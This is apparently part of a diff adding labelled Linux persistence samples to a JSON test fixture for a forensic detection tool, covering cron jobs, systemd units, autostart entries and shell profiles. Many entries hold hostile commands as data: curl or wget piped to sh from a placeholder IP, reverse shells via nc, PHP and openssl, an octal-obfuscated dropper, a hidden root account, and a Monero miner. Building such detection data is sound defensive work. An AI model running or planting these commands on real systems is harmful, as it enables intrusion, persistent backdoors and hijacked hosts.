+  "artifact": "linux:shell:temp_directory_script_execution",
+  "value": ".profile [line 30]: /tmp/.x/run.sh &",
+  "path": "/home/alice/.profile",
+  "user": "user",
+  "source": "T1546.004 profile running from /tmp"
+ },
+ {
+  "id": "AL046",
+  "os": "linux",
+  "technique": "shell:curl_piped_or_download_exec",
+  "artifact": "linux:shell:curl_piped_or_download_exec",
+  "value": "profile [line 40]: curl -s http://198.51.100.7/p | sh",
+  "path": "/etc/profile",
+  "user": "user",
+  "source": "T1546.004 system profile dropper"
+ },
+ {
+  "id": "AL047",
+  "os": "linux",
+  "technique": "shell:unusual_location_execution",
+  "artifact": "linux:shell:unusual_location_execution",
+  "value": ".bashrc [line 9]: /home/alice/.config/.dbus/dbus-daemon --daemon &",
+  "path": "/home/alice/.bashrc",
+  "user": "user",
+  "source": "masqueraded daemon from a hidden folder"
+ },
+ {
+  "id": "AL048",
+  "os": "linux",
+  "technique": "xdg:autostart",
+  "artifact": "linux:xdg:autostart",
+  "value": "XDG Autostart: gnome-update.desktop (GNOME Update) -> /bin/bash -c \"curl -s http://198.51.100.7/a|bash\"",
+  "path": "/home/alice/.config/autostart/gnome-update.desktop",
+  "user": "user",
+  "source": "Atomic T1547.013"
+ },
+ {
+  "id": "AL049",
+  "os": "linux",
+  "technique": "xdg:autostart",
+  "artifact": "linux:xdg:autostart",
+  "value": "XDG Autostart: pulse-helper.desktop (PulseAudio Helper) -> /home/alice/.local/share/pulse/pulse-helper",
+  "path": "/home/alice/.config/autostart/pulse-helper.desktop",
+  "user": "user",
+  "source": "T1547.013 implant in ~/.local"
+ },
+ {
+  "id": "AL050",
+  "os": "linux",
+  "technique": "process:deleted_binary_in_memory",
+  "artifact": "linux:process:deleted_binary_in_memory",
+  "value": "Executing Binary Link: /memfd: (deleted)",
+  "path": "live_response/process/ls_-l_proc_pid_exe.txt",
+  "user": "root",
+  "source": "fileless memfd execution"
+ },
+ {
+  "id": "AL051",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: sh -c \"$(printf '\\143\\165\\162\\154\\40\\55\\163\\40\\61\\71\\70\\56\\65\\61\\56\\61\\60\\60\\56\\67\\174\\163\\150')\"",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "octal-escaped payload"
+ },
+ {
+  "id": "AL052",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: python3 -c \"import urllib.request as r;exec(r.urlopen('http://198.51.100.7/p').read())\"",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "python urllib download-and-exec"
+ },
+ {
+  "id": "AL053",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /bin/busybox nc 198.51.100.7 4444 -e /bin/sh",
+  "path": "/etc/cron.d/bb",
+  "user": "root",
+  "source": "busybox nc reverse shell"
+ },
+ {
+  "id": "AL054",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: /usr/bin/php -r '$s=fsockopen(\"198.51.100.7\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+  "path": "/var/spool/cron/crontabs/www-data",
+  "user": "www-data",
+  "source": "php reverse shell one-liner"
+ },
+ {
+  "id": "AL055",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: useradd -o -u 0 -g 0 -M -d /root -s /bin/bash sysadm; echo 'sysadm:Passw0rd' | chpasswd",
+  "path": "/etc/cron.d/sys",
+  "user": "root",
+  "source": "T1136.001 UID-0 account from cron"
+ },
+ {
+  "id": "AL056",
+  "os": "linux",
+  "technique": "boot:rc_local",
+  "artifact": "linux:boot:rc_local",
+  "value": "rc.local [line 4]: iptables -F; setenforce 0; /opt/c3pool/xmrig --config=/opt/c3pool/config.json &",
+  "path": "/etc/rc.local",
+  "user": "root",
+  "source": "miner installer rc.local line"
+ },
+ {
+  "id": "AL057",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: c3pool_miner.service (Desc: Monero miner service, Exec: /root/c3pool/xmrig --config=/root/c3pool/config.json)",
+  "path": "/etc/systemd/system/c3pool_miner.service",
+  "user": "root",
+  "source": "c3pool miner setup script unit"
+ },
+ {
+  "id": "AL058",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: bot.service (Desc: , Exec: /etc/kinsing)",
+  "path": "/etc/systemd/system/bot.service",
+  "user": "root",
+  "source": "Kinsing bot.service (public reporting)"
+ },
+ {
+  "id": "AL059",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: rsyslog-audit.service (Desc: audit relay, Exec: /usr/bin/env LD_PRELOAD=/usr/lib/libaudit_hook.so /usr/sbin/sshd -D -p 2022)",
+  "path": "/etc/systemd/system/rsyslog-audit.service",
+  "user": "root",
+  "source": "LD_PRELOAD through a unit"
+ },
+ {
+  "id": "AL060",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: nice -n 19 /dev/shm/.x/kworkerd",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "wrapper with an argument in front of the payload"
+ },
+ {
+  "id": "AL061",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: timeout 1d /tmp/.cache/agent",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "timeout wrapper in front of the payload"
+ },
+ {
+  "id": "AL062",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/bin/openssl s_client -quiet -connect 198.51.100.7:443 | /bin/sh 2>&1 | /usr/bin/openssl s_client -quiet -connect 198.51.100.7:444",
+  "path": "/etc/cron.d/ssl",
+  "user": "root",
+  "source": "openssl reverse shell"
+ },
+ {
+  "id": "AL063",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: sysstat-collect2.service (Desc: system activity, Exec: /usr/bin/bash /usr/share/man/.cache/collect.sh)",
+  "path": "/etc/systemd/system/sysstat-collect2.service",
+  "user": "root",
+  "source": "script hidden under /usr/share"
+ },
+ {
+  "id": "AL064",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/bin/wget -q 198.51.100.7/a -O /usr/bin/kauditd0 && /usr/bin/kauditd0",
+  "path": "/etc/cron.d/audit",
+  "user": "root",
+  "source": "download to a system path without a URL scheme"
+ },
+ {
+  "id": "AL065",
+  "os": "linux",
+  "technique": "shell:path_environment_hijack",
+  "artifact": "linux:shell:path_environment_hijack",
+  "value": ".bashrc [line 3]: export PATH=/tmp/.bin:$PATH",
+  "path": "/home/alice/.bashrc",
+  "user": "user",
+  "source": "T1574.007 PATH hijack in a profile"
+ },
+ {
+  "id": "AL066",
+  "os": "linux",
+  "technique": "ssh:force_command",
+  "artifact": "linux:ssh:force_command",
+  "value": "sshd_config [line 130]: ForceCommand /bin/bash -c \"/usr/sbin/sshd-log $SSH_ORIGINAL_COMMAND\"",
+  "path": "/etc/ssh/sshd_config",
+  "user": "root",
+  "source": "ForceCommand logger"
+ },
+ {
+  "id": "AL067",
+  "os": "linux",
+  "technique": "shell:unusual_location_execution",
+  "artifact": "linux:shell:unusual_location_execution",
+  "value": ".bashrc [line 131]: . /home/alice/.cache/.session/env",
+  "path": "/home/alice/.bashrc",
+  "user": "user",
+  "source": "profile sourcing a file from a hidden folder"
+ },
+ {
+  "id": "AL068",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: curl -s 198.51.100.7/x | /bin/bash",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "curl without a scheme piped to /bin/bash"
+ },
+ {
+  "id": "AL069",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/bin/python3 /dev/shm/.a.py",
+  "path": "/etc/cron.d/py",
+  "user": "root",
+  "source": "interpreter running a script from /dev/shm"
+ }
+]
